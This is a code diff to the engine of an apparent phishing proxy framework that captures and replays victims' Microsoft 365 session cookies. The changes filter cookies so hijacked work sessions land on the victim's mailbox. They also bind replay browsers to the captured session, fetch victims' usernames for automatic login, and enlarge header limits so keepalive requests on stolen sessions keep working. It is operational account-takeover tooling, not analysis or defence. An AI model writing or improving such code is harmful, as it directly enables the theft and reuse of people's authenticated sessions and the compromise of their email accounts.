@@ -808,7 +808,7 @@ class Engine extends EventEmitter {
     // OWA into the cascade `/cascadeauth/...silentauth?auth=MsaOnly` path, which
     // fails against the captured ESTSAUTH and lands on the marketing page. Drop
     // them for a replay; OWA regenerates what it needs.
-    if (session.phishlet === 'microsoft') {
+    if (String(session.phishlet).startsWith('microsoft')) {
       const cascade = /^(Cascade\.|Ohp|ASLBSA|CAS_PROGRAM|SSRUserType|OH\.RNG|CS$)|\.AspNetCore\./;
       for (let i = cookies.length - 1; i >= 0; i--) if (cascade.test(cookies[i].name)) cookies.splice(i, 1);
     }
@@ -818,7 +818,7 @@ class Engine extends EventEmitter {
     // the MSA-only cascade path and lands on the marketing page. When the jar is
     // a WORK (AAD) session - i.e. it has `ESTSAUTH` - drop the MSA leftovers so
     // it settles on the captured account instead of a previous MSA login.
-    if (session.phishlet === 'microsoft' && cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
+    if (String(session.phishlet).startsWith('microsoft') && cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
       const msa = /^(MSP|PPLState$|JSHP?$|ANON$|WLSSC$|NAP$|MSCC$|OParams|SDIDC$|__Host-MSAAUTHP$|Cascade\.)/;
       for (let i = cookies.length - 1; i >= 0; i--) if (msa.test(cookies[i].name)) cookies.splice(i, 1);
     }
@@ -828,7 +828,7 @@ class Engine extends EventEmitter {
     // (`/cascadeauth/...silentauth?auth=MsaOnly`) path, which fails and lands on
     // the marketing page. A capture taken on a non-OWA page (e.g. the account
     // picker) lacks them, so plant the two constants for a microsoft replay.
-    if (session.phishlet === 'microsoft') {
+    if (String(session.phishlet).startsWith('microsoft')) {
       const have = new Set(cookies.map((c) => c.name));
       for (const [name, value] of [['OIDC', '1'], ['OWAAppIdType', 'Exchange']]) {
         if (have.has(name)) continue;
@@ -851,7 +851,23 @@ class Engine extends EventEmitter {
     // settles at once.
     const target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
     const targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    // Bind the replay browser to THIS session. The URL injector does this for
+    // pasted links, but the isolated browser plants the jar directly and used to
+    // arrive without a sid - so every replay opened a brand-new creds-less row
+    // (cluttering the list) and OWA's per-session service calls looked foreign.
+    const sidName = this.proxy
+      ? this.proxy.sessionCookieName((this.proxy.phishlets || []).find((p) => p.name === session.phishlet) || { name: session.phishlet })
+      : '__sable_sid';
+    cookies.push({
+      name: sidName, value: id, domain: this.baseDomain || '', path: '/',
+      secure: true, httpOnly: true, sameSite: 'Lax', expires: null, maxAge: null
+    });
     return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length };
+  }
+
+  // Username for an automatic identifier step on a replay boot.
+  loginName(id) {
+    try { return this.db && this.db.usernameFor ? this.db.usernameFor(id) : ''; } catch (err) { return ''; }
   }
 
   // `open: false` only mints the link (Copy link): the operator pastes it into a
@@ -867,7 +883,9 @@ class Engine extends EventEmitter {
       ttlMs,
       // Proxy session-cookie binding for this replay; cleared on serve so a
       // browser that replayed before does not re-bind to the older session.
-      sidName: this.proxy ? this.proxy.sessionCookieName(session.phishlet) : '__sable_sid',
+      sidName: this.proxy
+        ? this.proxy.sessionCookieName((this.proxy.phishlets || []).find((p) => p.name === session.phishlet) || { name: session.phishlet })
+        : '__sable_sid',
       sidDomain: this.baseDomain || '',
       sourceId: session.id
     });
@@ -1073,6 +1091,12 @@ class Engine extends EventEmitter {
         // Our own listener: the lab cert is the app CA, prod is ACME.
         rejectUnauthorized: false,
         timeout: 20000,
+        // Keepalive walks go through our own listener, which relays upstream
+        // headers (M365 stacks huge Set-Cookie bursts on /mail/). Node's default
+        // 16 KB response-header cap is smaller than one of those bursts, so the
+        // walk died with `HPE_HEADER_OVERFLOW` while the proxy itself (256 KB
+        // cap) was fine. Match the proxy's cap.
+        maxHeaderSize: 262144,
         headers: {
           host: u.host,
           cookie,
@@ -1105,7 +1129,7 @@ class Engine extends EventEmitter {
         }));
       });
       req.on('timeout', () => req.destroy(new Error('keepalive timeout')));
-      req.on('error', reject);
+      req.on('error', (err) => { err.keepaliveUrl = url; reject(err); });
       req.end();
     });
   }
